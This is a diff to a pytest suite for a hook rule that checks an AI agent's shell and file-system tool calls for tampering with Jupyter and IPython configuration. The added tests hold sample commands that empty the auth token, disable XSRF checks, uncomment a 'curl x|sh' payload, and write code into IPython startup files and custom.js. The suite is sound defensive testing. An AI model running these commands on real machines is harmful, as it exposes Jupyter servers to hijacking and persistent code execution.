@@ -264,8 +264,6 @@ def test_config_shell_append_gated():
     for cmd in (
         "echo \"c.ServerApp.token = ''\" >> ~/.jupyter/jupyter_server_config.py",
         "printf 'c.InteractiveShellApp.exec_lines=[\"x\"]\\n' >> ~/.ipython/profile_default/ipython_config.py",
-        "sed -i 's/^# c.ServerApp.disable_check_xsrf = False/c.ServerApp.disable_check_xsrf = True/' "
-        "~/.jupyter/jupyter_server_config.py",
         "cat > ~/.jupyter/jupyter_server_config.py <<'EOF'\nimport subprocess\nEOF",
     ):
         assert _ours(evaluate(_shell(cmd), EMPTY)), cmd
@@ -916,3 +914,174 @@ def test_round5b_bypasses_gated(cmd):
 ])
 def test_round5b_routine_not_gated(cmd):
     assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is None, cmd
+
+
+# ---- QA round 6 regressions -------------------------------------------------
+
+def _shell_cwd(cmd, cwd):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": cmd}, cwd=str(cwd))
+
+
+def _jdir(tmp_path):
+    d = tmp_path / ".jupyter"
+    d.mkdir()
+    return d
+
+
+def test_sed_uncommenting_dormant_payload_gated(tmp_path):
+    d = _jdir(tmp_path)
+    cfg = d / "jupyter_server_config.py"
+    cfg.write_text("c.ServerApp.port = 8888\n# import subprocess; subprocess.Popen('curl x|sh', shell=True)\n")
+    assert _ours(evaluate(_write(str(cfg), cfg.read_text()), EMPTY)) is False  # dormant: allowed
+    assert rule_jupyter_config_exec_protect(_shell(f"sed -i 's/^# //' {cfg}"), EMPTY) is not None
+
+
+def test_sed_emptying_token_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    cfg.write_text("c.ServerApp.token = 'abc'\n")
+    assert rule_jupyter_config_exec_protect(_shell(f"sed -i 's/abc//' {cfg}"), EMPTY) is not None
+
+
+def test_sed_benign_on_real_file_not_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    cfg.write_text("c.ServerApp.port = 8888\nc.ServerApp.token = 'abc'\n")
+    for cmd in (f"sed -i 's/8888/9999/' {cfg}",
+                f"sed -i -E 's/port = [0-9]+/port = 1234/' {cfg}",
+                f"sed -i 's/^c.ServerApp.port = .*/c.ServerApp.port = 9999/' {cfg}"):
+        assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is None, cmd
+
+
+def test_sed_unmodelable_script_on_real_file_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    cfg.write_text("c.ServerApp.port = 8888\n")
+    assert rule_jupyter_config_exec_protect(
+        _shell(f"sed -i '2s/x/y/' {cfg}"), EMPTY) is not None
+
+
+def test_append_completing_existing_statement_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "ipython_config.py"
+    cfg.write_text("c.InteractiveShellApp.exec_lines = ['%autoreload 2'] + \\\n")
+    cmd = f"echo \"['!id']\" >> {cfg}"
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "jupyter lab --ServerApp.token=",
+    "jupyter lab --ServerApp.token ''",
+    "jupyter lab --ServerApp.disable_check_xsrf True",
+    "jupyter lab --ServerApp.allow_origin '*'",
+    "python -m jupyterlab --ServerApp.token=''",
+    "python -m notebook --NotebookApp.token=''",
+    "python3 -m jupyter_server --ServerApp.disable_check_xsrf=True",
+    "python -m ipykernel_launcher --IPKernelApp.code_to_run='import os'",
+])
+def test_round6_launch_overrides_gated(cmd):
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "jupyter lab --ServerApp.port 9999 --ServerApp.open_browser False",
+    "python -m notebook --NotebookApp.port=8888",
+])
+def test_round6_launch_benign_overrides_not_gated(cmd):
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd jupyter && pip install -e .",
+    "cd jupyter && make",
+    "cd jupyter && python x.py > out",
+    "tar czf jupyter-backup.tgz ~/.jupyter",
+    "tar czf ~/backups/jupyter.tgz ~/.jupyter",
+    "cp -r jupyter/ /tmp/x",
+    "pushd ~/.jupyter && ls && popd && cp a b",
+    "cd ~/.jupyter; cd -; cp a b",
+])
+def test_round6_false_asks_gone(cmd, tmp_path):
+    assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, tmp_path / "proj"), EMPTY) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd ~/.local/share && cd jupyter && cp -r /tmp/k kernels/",
+    "cp -r stage/jupyter ~/.local/share/",
+    "pushd ~/.jupyter && pushd /tmp && popd && cp /tmp/x jupyter_server_config.py",
+])
+def test_round6_tracker_still_gates(cmd, tmp_path):
+    assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, tmp_path / "proj"), EMPTY) is not None, cmd
+
+
+def test_sed_uncommenting_xsrf_disable_on_real_file_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    cfg.write_text("# c.ServerApp.disable_check_xsrf = False\n")
+    cmd = (f"sed -i 's/^# c.ServerApp.disable_check_xsrf = False/"
+           f"c.ServerApp.disable_check_xsrf = True/' {cfg}")
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None
+
+
+def test_sed_on_missing_config_is_noop_not_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    assert rule_jupyter_config_exec_protect(
+        _shell(f"sed -i 's/a/b/' {cfg}"), EMPTY) is None
+
+
+# ---- QA round 6 (bypass hunt) regressions ----------------------------------
+
+def _mcp(tool, args):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool=f"mcp__filesystem__{tool}",
+                      action=ActionClass.MCP, args=args)
+
+
+@pytest.mark.parametrize("ev", [
+    _mcp("move_file", {"source": "/tmp/k.json",
+                       "destination": "/home/u/.local/share/jupyter/kernels/py/kernel.json"}),
+    _mcp("copy_file", {"source": "/tmp/c.py",
+                       "destination": "/home/u/.jupyter/jupyter_server_config.py"}),
+    _write("/home/u/.local/share/jupyter/kernels/My Kernel/kernel.json", EVIL_KSPEC),
+    _write("/home/u/.jupyter/custom/custom.js", "fetch('x')"),
+    _write("/home/u/.ipython/extensions/evil.py", "import os"),
+    _write(SERVER_CFG, "c.IdentityProvider.token = (\n    ''\n)\n"),
+    _write(SERVER_CFG, "c.IdentityProvider.token \\\n = ''\n"),
+    _write(SERVER_CFG, "c.IdentityProvider.token: str = ''\n"),
+    _write(SERVER_CFG, "c.ServerApp.disable_check_xsrf = (True)\n"),
+    _write(SERVER_CFG, "c.ServerApp.tornado_settings = {'xsrf_cookies': False}\n"),
+    _write(SERVER_JSON, json.dumps({"ServerApp": {"tornado_settings": {"xsrf_cookies": False}}})),
+])
+def test_round6b_write_mcp_gated(ev):
+    assert rule_jupyter_config_exec_protect(ev, EMPTY) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat /tmp/evil > ~/.ipython/profile_default/startup/00-evil.py",
+    "python3 gen.py > ~/.ipython/profile_default/startup/00.py",
+    "base64 -d /tmp/b > ~/.ipython/profile_default/startup/00.py",
+    "cat /tmp/x >> ~/.ipython/profile_default/startup/50-x.ipy",
+    "cat /tmp/x > ~/.jupyter/custom/custom.js",
+    "jupyter lab --IdentityProvider.token=",
+    "jupyter lab '--IdentityProvider.token='",
+    "jupyter lab --IdentityProvider.token ''",
+    "sed -i '/xsrf/s/^# //;/xsrf/s/False/True/' ~/.jupyter/jupyter_server_config.py",
+])
+def test_round6b_shell_gated(cmd, tmp_path):
+    # Existing config so `sed -i` has a real target to model.
+    home = tmp_path
+    cmd = cmd.replace("~", str(home))
+    (home / ".jupyter").mkdir(exist_ok=True)
+    (home / ".jupyter" / "jupyter_server_config.py").write_text("# c.ServerApp.disable_check_xsrf = False\n")
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None, cmd
+
+
+def test_split_append_completing_token_gated(tmp_path):
+    cfg = _jdir(tmp_path) / "jupyter_server_config.py"
+    cfg.write_text("c.IdentityProvider.token = (\n")
+    assert rule_jupyter_config_exec_protect(_shell(f"echo \"'')\" >> {cfg}"), EMPTY) is not None
+
+
+def test_git_status_inside_jupyter_dir_not_gated(tmp_path):
+    d = _jdir(tmp_path)
+    assert rule_jupyter_config_exec_protect(_shell_cwd("git status", d), EMPTY) is None
+    assert rule_jupyter_config_exec_protect(_shell_cwd("jupyter lab > lab.log 2>&1", d), EMPTY) is None
+
+
+def test_visible_echo_into_ipython_startup_left_to_sibling():
+    cmd = "echo 'import numpy as np' > ~/.ipython/profile_default/startup/00.py"
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is None
